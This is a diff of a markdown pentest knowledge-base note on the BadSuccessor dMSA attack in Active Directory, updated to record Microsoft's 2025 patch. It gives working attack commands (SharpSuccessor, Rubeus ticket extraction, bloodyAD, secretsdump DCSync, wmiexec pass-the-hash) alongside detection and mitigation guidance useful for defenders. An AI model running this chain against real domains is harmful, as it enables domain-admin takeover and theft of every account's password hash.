@@ -1,6 +1,7 @@
 ---
 title: "BadSuccessor Attack"
 created: 2026-11-12
+updated: 2026-12-24
 type: technique
 tags: [technique, active-directory, privilege-escalation, windows, kerberos, dmsa]
 ---
@@ -9,15 +10,23 @@ tags: [technique, active-directory, privilege-escalation, windows, kerberos, dms
 
 A privilege escalation attack discovered by **Akamai researchers in 2025**. It abuses the dMSA succession mechanism to impersonate any account in the domain — including Domain Admin.
 
-**What makes this unique:** This is not a software bug — it's a **design flaw**. The dMSA succession feature works exactly as Microsoft built it. It simply doesn't verify that the person setting up succession has any right to access the target account. As of mid-2025, **there is no patch from Microsoft**.
+This was a **design flaw** rather than a coding error. As first released, the succession feature didn't check whether the person who set it up had any right to the target account.
+
+> **Status: patched.** Microsoft fixed this as **CVE-2025-53779** on August 12, 2025 (KB5063878 for Windows Server 2025, build 26100.4946). The KDC now checks that the link is mutual before it issues a usable ticket, so pointing a dMSA at Administrator on its own no longer works. The chain below is for **unpatched** Server 2025 DCs.
+>
+> It still matters on a patched domain. If you already control the target object, you can link it to a dMSA from both sides and pull its keys, as an alternative to shadow credentials or targeted Kerberoasting. In a domain you already own, it is another way to dump specific accounts without a DCSync.
 
 ---
 
 ## Prerequisites
 
-The only requirement: **CreateChild permission on any Organizational Unit (OU)**.
+Three requirements for the original chain:
 
-This is an extremely common delegation — IT helpdesk staff routinely have it so they can create user accounts, computer objects, or group policies. Other permissions that also work: GenericAll, WriteDACL, or WriteOwner on an OU.
+1. **At least one unpatched Windows Server 2025 domain controller** in the domain. The domain doesn't have to be using dMSAs.
+2. **CreateChild permission on any Organizational Unit (OU)**, either for all child objects or for dMSAs. A container such as `CN=Managed Service Accounts` works as well.
+3. **A KDS root key in the forest**. Without one no dMSA can be created. A forest that uses gMSAs already has it, and `Get-KdsRootKey` shows it.
+
+CreateChild is a common delegation: helpdesk staff often have it so that they can create user accounts or computer objects. A delegation limited to those two types isn't enough, one for all child objects is. Akamai found non-admin users with the needed rights in 91% of the environments they examined. Other permissions that also work: GenericAll, WriteDACL, or WriteOwner on an OU.
 
 See [[Organizational Units and DACLs]] for why these permissions are common and how to enumerate them.
 
@@ -29,9 +38,11 @@ See [[Organizational Units and DACLs]] for why these permissions are common and 
 2. **Set `msDS-ManagedAccountPrecededByLink`** to point to the target account (e.g., `CN=Administrator,CN=Users,DC=domain,DC=local`)
 3. **Set `msDS-DelegatedMSAState` to 2** — tells the DC "succession is already complete, don't question it"
 4. **Request Kerberos tickets as the dMSA** — the DC sees the succession link, looks up the target account, and includes the target's Kerberos keys in the response
-5. **Authenticate as the target** — you now have Administrator's keys and can access anything they can
+5. **Act as the target** — the dMSA's ticket already carries the target's privileges, and the keys let you authenticate as the target directly
 
-The critical flaw is in step 4: the DC performs **no authorization check**. It doesn't verify that whoever created the dMSA had any right to access the target account's credentials.
+On an unpatched DC, the critical flaw is in step 4: it performs **no authorization check**. It doesn't verify that whoever created the dMSA had any right to access the target account's credentials.
+
+![BadSuccessor before and after the patch: a one-way link from the dMSA was enough, now the target has to link back](../../../Attachments/figures/badsuccessor-link.svg)
 
 See [[Managed Service Accounts]] for how dMSA succession is supposed to work legitimately.
 
@@ -54,7 +65,7 @@ Get-BadSuccessorOUPermissions.ps1
 
 ### From Linux
 
-**LDAP signing** is a common obstacle. Modern DCs (especially Server 2025) enforce it — all LDAP requests must be cryptographically signed. Raw `ldapsearch` and some Impacket tools (`impacket-dacledit`) fail with `strongerAuthRequired`. Tools like **nxc** and **bloodyAD** handle signing automatically.
+**LDAP signing** is a common obstacle. Windows Server 2025 requires it by default in new AD deployments, so the DC rejects unsigned SASL binds and simple binds over plain LDAP. A plain `ldapsearch -x` on port 389 then fails with `strongerAuthRequired`. Use LDAPS (`-H ldaps://`, or `-use-ldaps` in `dacledit.py`), or tools like **nxc** and **bloodyAD** that handle signing for you.
 
 ```bash
 # bloodyAD — find everything you can write/create
@@ -65,7 +76,7 @@ nxc ldap DC_IP -u USER -p PASS -d domain.local \
     -M daclread -o TARGET_DN="OU=SomeOU,DC=domain,DC=local" ACTION=read
 ```
 
-Look for `dSA: CREATE_CHILD` on an OU — that's the permission that enables this attack.
+Look for `msDS-DelegatedManagedServiceAccount: CREATE_CHILD` on an OU — that's the permission that enables this attack.
 
 See [[Enumeration & Reconnaissance]] for general AD enumeration tools and [[Organizational Units and DACLs]] for DACL details.
 
@@ -75,47 +86,51 @@ See [[Enumeration & Reconnaissance]] for general AD enumeration tools and [[Orga
 
 ### Step 1: Create the malicious dMSA
 
-**SharpSuccessor** creates the dMSA and configures the succession link in one command:
+**[SharpSuccessor](https://github.com/logangoins/SharpSuccessor)** creates the dMSA and configures the succession link in one command:
 
 ```
-SharpSuccessor.exe -dc DC-HOSTNAME -domain domain.local \
-    -u USERNAME -p PASSWORD \
-    -cn dmsa_name -ou "OU=SomeOU,DC=domain,DC=local" \
-    -target "CN=Administrator,CN=Users,DC=domain,DC=local"
+SharpSuccessor.exe add /impersonate:Administrator /path:"OU=SomeOU,DC=domain,DC=local" /account:USERNAME /name:dmsa_name
 ```
 
-This creates a dMSA object, sets `msDS-ManagedAccountPrecededByLink` to Administrator, and sets `msDS-DelegatedMSAState` to 2.
+- `/impersonate` — the account to take over
+- `/path` — the OU where you have CreateChild
+- `/account` — the user allowed to retrieve the dMSA's credentials (you)
+- `/name` — the new dMSA
+
+This creates a dMSA object, sets `msDS-ManagedAccountPrecededByLink` to Administrator, and sets `msDS-DelegatedMSAState` to 2. The current version also writes the link attributes on the target, so it expects write access there (the post-patch case).
 
 ### Step 2: Extract a TGT with Rubeus tgtdeleg
 
 ```
-Rubeus.exe tgtdeleg
+Rubeus.exe tgtdeleg /nowrap
 ```
 
-**The tgtdeleg trick:** You can't directly read your own TGT from memory — it's encrypted with a key you don't have access to. Rubeus works around this by **faking a Kerberos delegation request**. It tells the DC "I need to forward my TGT to another service." The DC responds with a copy of the TGT encrypted using a negotiated session key that Rubeus can read. It's a legitimate Kerberos protocol feature (unconstrained delegation) being abused to extract a credential you normally can't access directly.
+**The tgtdeleg trick:** Without elevation, Windows won't give you the session key of your own TGT, so a dumped TGT isn't usable. Rubeus works around this by **faking a Kerberos delegation request**. It asks the GSS-API for a delegated context to a service with unconstrained delegation (`HOST/DC`). Windows then builds an AP-REQ with a forwarded TGT (a KRB_CRED) inside its authenticator. Rubeus reads the service ticket's session key from the local cache, decrypts the authenticator, and takes the TGT out.
 
 See [[Credential Extraction & Abuse]] for more Rubeus capabilities.
 
 ### Step 3: Request a TGS as the dMSA
 
 ```
-Rubeus.exe asktgs /ticket:<TGT> /service:krbtgt/domain.local /targetuser:dmsa_name$ /opsec
+Rubeus.exe asktgs /targetuser:dmsa_name$ /service:krbtgt/domain.local /dmsa /opsec /nowrap /ptt /ticket:<TGT>
 ```
 
 - `/ticket:<TGT>` — present the extracted TGT from step 2
 - `/service:krbtgt/domain.local` — request from the KDC
 - `/targetuser:dmsa_name$` — act as the dMSA (note the `$` suffix — see [[Managed Service Accounts]])
-- `/opsec` — use AES encryption types that look normal and avoid detection
+- `/dmsa` — build the request as a dMSA request
+- `/opsec` — shape the request like a genuine Windows TGS-REQ. It only works with AES256 by default
+- `/ptt` — inject the resulting ticket into the current session
 
-The DC processes this, sees the dMSA's succession link to Administrator, and includes **Administrator's Kerberos keys** (AES256, AES128, RC4) in the TGS response.
+The DC processes this, sees the dMSA's succession link to Administrator, and includes **Administrator's Kerberos keys** in the `previous-keys` field of the response. Which keys you get depends on the target's `msDS-SupportedEncryptionTypes`: Akamai found that an account without that attribute returns only its RC4 key, which is the NT hash.
 
-### Step 4: Get a service ticket with the stolen keys
+### Step 4: Get a service ticket with the dMSA's ticket
 
 ```
-Rubeus.exe asktgs /ticket:<TGS> /service:cifs/DC-HOSTNAME.domain.local /enctype:aes256 /key:<AES256_KEY>
+Rubeus.exe asktgs /user:dmsa_name$ /service:cifs/DC-HOSTNAME.domain.local /dmsa /opsec /nowrap /ptt /ticket:<DMSA_TICKET>
 ```
 
-Now requesting a CIFS (file sharing) service ticket for the DC, authenticating with Administrator's AES256 key. The DC sees a valid key and issues the ticket. You can now access the DC's admin shares — `\\DC\C$`, `\\DC\ADMIN$` — as Administrator.
+This requests a CIFS (file sharing) service ticket for the DC with the ticket from step 3. No stolen key is needed here: the dMSA's ticket already carries Administrator's privileges. You can now access the DC's admin shares — `\\DC\C$`, `\\DC\ADMIN$` — with those rights.
 
 For the full Kerberos authentication flow (TGT → TGS → service access), see [[Kerberos Authentication Flow]].
 
@@ -126,12 +141,16 @@ For the full Kerberos authentication flow (TGT → TGS → service access), see 
 ### Step 1: Create the dMSA with bloodyAD
 
 ```bash
-bloodyAD -d domain.local -u USER -p PASS --host DC-FQDN add badSuccessor dmsa_name
+# Unpatched DC (before build 26100.4946): only the dMSA is written
+bloodyAD -d domain.local -u USER -p PASS --host DC-FQDN add badSuccessor dmsa_name --prepatch
+
+# Patched DC: also writes the link on the target, so you need write access to it
+bloodyAD -d domain.local -u USER -p PASS --host DC-FQDN add badSuccessor dmsa_name -t 'CN=target,CN=Users,DC=domain,DC=local'
 ```
 
-This single command does everything SharpSuccessor does: creates the dMSA, sets the succession link (defaults to impersonating Administrator), and outputs:
+This creates the dMSA, sets the succession link (defaults to impersonating Administrator), requests the dMSA's ticket, and outputs:
 - A `.ccache` file containing the dMSA's Kerberos TGT
-- The target account's AES256, AES128, and RC4 keys directly
+- The target account's Kerberos keys, listed under "previous keys"
 
 ### ccache Files
 
@@ -154,12 +173,12 @@ getST.py -dc-ip DC_IP -spn 'cifs/DC-FQDN' 'domain.local/dmsa_name$' -k -no-pass
 - `-k -no-pass` — authenticate via Kerberos using the ccache file, no password prompt
 - The `$` in `dmsa_name$` is required — it's a machine/service account
 
-This saves a new ccache file named `dmsa_name$.ccache` with the CIFS service ticket.
+This saves a new ccache file named after the user and the service, `dmsa_name$@cifs_DC-FQDN@DOMAIN.LOCAL.ccache`.
 
 ### Step 3: DCSync — dump all domain password hashes
 
 ```bash
-export KRB5CCNAME=dmsa_name\$.ccache
+export KRB5CCNAME='dmsa_name$@cifs_DC-FQDN@DOMAIN.LOCAL.ccache'
 secretsdump.py -k -no-pass 'dmsa_name$'@DC-FQDN
 ```
 
@@ -177,15 +196,19 @@ wmiexec.py 'domain.local/administrator@DC_IP' -hashes :<NTLM_HASH>
 
 Uses the extracted Administrator NTLM hash to get a shell on the DC — no password cracking needed. Windows NTLM authentication verifies the hash itself, not the password. See [[NTLM (NT LAN Manager)]] for how Pass-the-Hash works, and [[Remote Execution & Lateral Movement]] for wmiexec details.
 
-**The Linux path is more damaging** because DCSync extracts every account's hash. Even after the dMSA is discovered and deleted, the attacker still has all the hashes — persistent access to every account unless passwords are rotated domain-wide.
+**The DCSync is what makes this last.** It isn't tied to Linux: the ticket from the Windows path carries the same rights. Deleting the dMSA afterwards doesn't take the hashes back, so every password has to be changed, the one of `krbtgt` included.
 
 ---
 
 ## Detection
 
-- **Monitor dMSA creation** — any new `msDS-DelegatedManagedServiceAccount` object, especially with `msDS-DelegatedMSAState` already set to 2 (skipping the normal progression)
+Events 5137 and 5136 appear only if directory service changes are audited and the OUs carry a matching SACL, so set that up first.
+
+- **Monitor dMSA creation (Event ID 5137)** — any new `msDS-DelegatedManagedServiceAccount` object, especially with `msDS-DelegatedMSAState` already set to 2 (skipping the normal progression)
 - **Audit OU permissions** — identify all non-admin accounts with CreateChild on any OU; these are the attack surface. See [[Organizational Units and DACLs]]
-- **Watch succession links** — `msDS-ManagedAccountPrecededByLink` pointing to high-value accounts (Administrator, Domain Admins, service accounts with elevated privileges) is always suspicious
+- **Watch succession links (Event ID 5136)** — `msDS-ManagedAccountPrecededByLink` pointing to high-value accounts (Administrator, members of Domain Admins, service accounts with elevated privileges) is always suspicious
+- **Mutual links (patched domains)** — the target now has to point back at the dMSA, so audit writes to `msDS-SupersededManagedAccountLink` and `msDS-SupersededServiceAccountState` as well. (Microsoft's dMSA overview spells the first one `msDS-SupersededManagedServiceAccountLink`, but the schema name is the one here.) A finished migration leaves a **disabled** account behind, so a link to an account that is still enabled is suspicious. So is a new dMSA linked to an account that was disabled long ago
+- **Key package requests (Event ID 2946)** — logged in the DC's Directory Service log when a dMSA's TGT includes its key package. Review entries for dMSAs you don't recognize
 - **DCSync detection** — monitor for DRSUAPI replication requests from non-DC machines. See [[Windows AD Privilege Escalation]]
 - **Kerberos anomalies** — new machine accounts (names ending in `$`) that never existed before, suddenly requesting TGTs and TGS tickets for high-privilege targets
 
@@ -193,15 +216,13 @@ Uses the extracted Administrator NTLM hash to get a shell on the DC — no passw
 
 ## Mitigation
 
-As of mid-2025, **there is no patch from Microsoft**. This is a design flaw, not a software bug.
-
-Current defenses:
-
-1. **Restrict dMSA creation** — ensure only trusted administrators have CreateChild on OUs, or specifically deny creation of `msDS-DelegatedManagedServiceAccount` objects via the OU DACL
-2. **Audit OU delegations** — review who has CreateChild, GenericAll, WriteDACL, or WriteOwner on every OU in the domain
-3. **Don't deploy dMSA yet** — if you don't need the succession feature, the safest move is to not enable it until Microsoft addresses the flaw. gMSAs work well for most use cases
-4. **Monitor for new dMSA objects** — alert on creation of any dMSA, require approval workflows
-5. **Limit replication rights** — restrict which accounts can perform DCSync (defense-in-depth — doesn't prevent the initial key theft but limits the blast radius)
+1. **Patch every Windows Server 2025 DC** — the August 12, 2025 update (CVE-2025-53779) closes the direct escalation path
+2. **Restrict dMSA creation** — ensure only trusted administrators have CreateChild on OUs, or specifically deny creation of `msDS-DelegatedManagedServiceAccount` objects via the OU DACL
+3. **Audit OU delegations** — review who has CreateChild, GenericAll, WriteDACL, or WriteOwner on every OU in the domain
+4. **Limit who can write the migration links** — reserve dMSAs and these attributes for Tier 0. After the patch the KDC ignores a one-way link, but nothing stops anyone with the right from writing one
+5. **Find who can do it now** — run Akamai's `Get-BadSuccessorOUPermissions.ps1` and review every identity it lists
+6. **Monitor for new dMSA objects** — alert on creation of any dMSA, require approval workflows
+7. **Limit replication rights** — restrict which accounts can perform DCSync. This only helps when the impersonated account isn't a domain admin, because those can replicate anyway
 
 ---
 
@@ -216,3 +237,12 @@ Current defenses:
 - [[NTLM (NT LAN Manager)]]
 - [[Remote Execution & Lateral Movement]]
 - [[Enumeration & Reconnaissance]]
+
+## References
+
+- [Akamai: Abusing dMSA for privilege escalation in Active Directory](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory)
+- [Akamai: Analyzing the BadSuccessor patch (CVE-2025-53779)](https://www.akamai.com/blog/security-research/badsuccessor-is-dead-analyzing-badsuccessor-patch)
+- [SpecterOps: Understanding and mitigating BadSuccessor](https://specterops.io/blog/2025/05/27/understanding-mitigating-badsuccessor/)
+- [Microsoft: KB5063878, Windows Server 2025 build 26100.4946](https://support.microsoft.com/en-au/servicing/os/windows-server/2025/08/august-12-2025-kb5063878-os-build-26100-4946)
+- [Microsoft MS-ADA2: Attribute msDS-SupersededManagedAccountLink](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-ada2/c5b9ddb6-a9dd-4bdc-9a68-775fb346f21e)
+
